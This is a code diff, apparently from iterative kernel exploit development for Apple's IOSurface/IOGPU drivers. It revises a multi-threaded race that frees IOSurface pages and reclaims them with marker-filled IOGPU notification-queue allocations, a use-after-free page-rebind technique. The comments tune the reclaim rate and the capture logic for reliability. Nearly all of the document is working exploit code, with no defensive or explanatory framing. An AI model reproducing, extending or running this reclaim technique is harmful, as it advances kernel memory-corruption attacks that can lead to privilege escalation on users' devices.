@@ -45,10 +45,11 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P197_BUILD   @"p197-nq-rebind-v1"
+#define P197_BUILD   @"p197-nq-rebind-v2-sidfill"
 #define P197_SECONDS 12
 #define P197_RACERS  4
 #define P197_NQ_BATCH 8
+#define P197_NQ_MAX   400
 
 typedef mach_port_t io_service_t;
 typedef mach_port_t io_connect_t;
@@ -109,6 +110,7 @@ struct p197_shared {
     atomic_int nqCount;
     uint64_t nqMaps[64];
     atomic_ullong nqSeq;
+    io_connect_t nqUc;   /* v2: R3's persistent connection, closed by the tap */
 };
 
 static CFDictionaryRef p197_dict(void) {
@@ -134,11 +136,19 @@ static void *p197_r1(void *u) {
         if (!f) { atomic_fetch_add(&s->nulls, 1); continue; }
         atomic_fetch_add(&s->lookups, 1);
         void *fb = p197_sfBase(f);
-        uint64_t q0 = 0;
+        uint64_t q0 = 0, q100 = 0, q800 = 0;
         if (!fb || p197_rq((volatile uint64_t *)fb, &q0) != 0) { CFRelease(f); continue; }
         if (q0 == P197_SURF_MARK(sid)) { atomic_fetch_add(&s->intact, 1); CFRelease(f); continue; }
+        /* v2: the NQ marker lives at +0x100 (clear of the IODataQueue header);
+           check there and +0x800. q0-divergence with NO NQ marker = the p194
+           receipt classes (foreign/zero) — keep racing, do not capture, so the
+           NQ pages get their chance. */
+        p197_rq((volatile uint64_t *)((uint8_t *)fb + 0x100), &q100);
+        p197_rq((volatile uint64_t *)((uint8_t *)fb + 0x800), &q800);
+        if ((q100 >> 48) != 0xC197 && (q800 >> 48) != 0xC197) { CFRelease(f); continue; }
         volatile uint64_t *w = (volatile uint64_t *)fb;
         for (int k = 0; k < 8; k++) s->dump[k] = w[k];
+        s->dump[2] = q100; s->dump[3] = q800;   /* keep the marker qwords for the verdict */
         s->zsid = sid; s->zbase = fb; s->held = f;
         atomic_store(&s->stop, true);
         return NULL;
@@ -156,7 +166,9 @@ static void *p197_r2(void *u) {
         uint32_t sid = p197_sfGetID(v);
         void *b = p197_sfBase(v);
         if (b) { volatile uint64_t *w = (volatile uint64_t *)b;
-                 uint64_t m = P197_SURF_MARK(k & 0xffffff); k++;
+                 uint64_t m = P197_SURF_MARK(sid);   /* v2: fill the SID's magic —
+                     own-family mid-fill recycles then read INTACT (the v1
+                     counter fill made every benign recycle a capture, 9/9) */
                  for (int i = 0; i < 8; i++) w[i] = m; }
         if (sid) atomic_store(&s->hot_sid, sid);
         CFRelease(v);
@@ -166,47 +178,41 @@ static void *p197_r2(void *u) {
 }
 
 static void *p197_r3(void *u) {
-    /* the NQ churn: batches of exact-page kernel allocations, marker-filled,
-       held ~200 ms, freed by closing the connection — continuous competition
-       for the freed surface pages. Each batch's maps publish to s->nqMaps. */
+    /* v2 the NQ churn: ONE persistent connection for the whole race,
+       CONTINUOUS exact-page creates with markers — no per-batch open/close
+       (v1's per-batch cycle managed only 1 batch per tap, far too slow to
+       compete). The pages stay HELD and live: an NQ allocation taking a
+       freed surface page IS the rebind. Markers at +0x100 and +0x800.
+       Cleanup: the caller closes the connection at race end. */
     struct p197_shared *s = (struct p197_shared *)u;
+    io_service_t svc = p197_getsvc ? p197_getsvc(*p197_mainPort, p197_match("IOGPU")) : 0;
+    io_connect_t uc = 0;
+    if (!svc || p197_ioopen(svc, mach_task_self_, 1, &uc) != 0 || !uc) {
+        if (svc) p197_objrel(svc);
+        s->nqUc = 0;
+        return NULL;
+    }
+    p197_objrel(svc);
+    s->nqUc = uc;
+    uint64_t seq = 0;
     while (!atomic_load(&s->stop)) {
-        io_service_t svc = p197_getsvc ? p197_getsvc(*p197_mainPort, p197_match("IOGPU")) : 0;
-        io_connect_t uc = 0;
-        if (!svc || p197_ioopen(svc, mach_task_self_, 1, &uc) != 0 || !uc) {
-            if (svc) p197_objrel(svc);
-            usleep(20000);
+        uint64_t in[2] = { 0x1fd, 0x1c };
+        struct { uint64_t mem; uint32_t id; uint32_t pad; } out;
+        size_t osz = sizeof out;
+        memset(&out, 0, sizeof out);
+        if (p197_call(uc, P197_SEL_NQ_CREATE, in, 2, NULL, 0, NULL, NULL, &out, &osz) != 0 || !out.mem) {
+            usleep(2000);
             continue;
         }
-        p197_objrel(svc);
-        uint64_t maps[P197_NQ_BATCH];
-        int got = 0;
-        for (int i = 0; i < P197_NQ_BATCH; i++) {
-            uint64_t in[2] = { 0x1fd, 0x1c };
-            struct { uint64_t mem; uint32_t id; uint32_t pad; } out;
-            size_t osz = sizeof out;
-            memset(&out, 0, sizeof out);
-            if (p197_call(uc, P197_SEL_NQ_CREATE, in, 2, NULL, 0, NULL, NULL, &out, &osz) != 0)
-                break;
-            if (!out.mem) break;
-            maps[got++] = out.mem;
-        }
-        if (got > 0) {
-            uint64_t seq = atomic_fetch_add(&s->nqSeq, 1);
-            /* marker at +0x100 (clear of the IODataQueue header), unique per batch */
-            for (int i = 0; i < got; i++) {
-                volatile uint64_t *w = (volatile uint64_t *)(uintptr_t)maps[i];
-                w[0x100 / 8] = P197_NQ_MARK_BASE | (uint64_t)(seq & 0xffff) | ((uint64_t)i << 16);
-            }
-            int base = atomic_load(&s->nqCount);
-            if (base + got <= 64) {
-                for (int i = 0; i < got; i++) s->nqMaps[base + i] = maps[i];
-                atomic_store(&s->nqCount, base + got);
-            }
-            usleep(200000);   /* hold: the marker pages are LIVE kernel allocations */
-        }
-        p197_ioclose(uc);     /* frees the batch — back into the pool */
-        atomic_store(&s->nqCount, 0);   /* simple reset: maps are stale after close */
+        volatile uint64_t *w = (volatile uint64_t *)(uintptr_t)out.mem;
+        uint64_t mark = P197_NQ_MARK_BASE | (uint64_t)(seq & 0xffff);
+        w[0x100 / 8] = mark;
+        w[0x800 / 8] = mark;
+        seq++;
+        atomic_fetch_add(&s->nqSeq, 1);
+        int base = atomic_load(&s->nqCount);
+        if (base + 1 <= 64) { s->nqMaps[base] = out.mem; atomic_store(&s->nqCount, base + 1); }
+        if ((seq & 0x1f) == 0) atomic_store(&s->nqCount, 0);  /* ring: keep the freshest 32 */
     }
     return NULL;
 }
@@ -281,6 +287,7 @@ static void *p197_r3(void *u) {
     for (int i = 0; i < P197_RACERS; i++) pthread_join(r1[i], NULL);
     pthread_join(r2, NULL);
     pthread_join(r3, NULL);
+    if (sh->nqUc) { p197_ioclose(sh->nqUc); sh->nqUc = 0; }   /* frees every held NQ page */
 
     L([NSString stringWithFormat:@"racer: lookups=%llu nulls=%llu intact=%llu captured=%s",
        (unsigned long long)atomic_load(&sh->lookups),
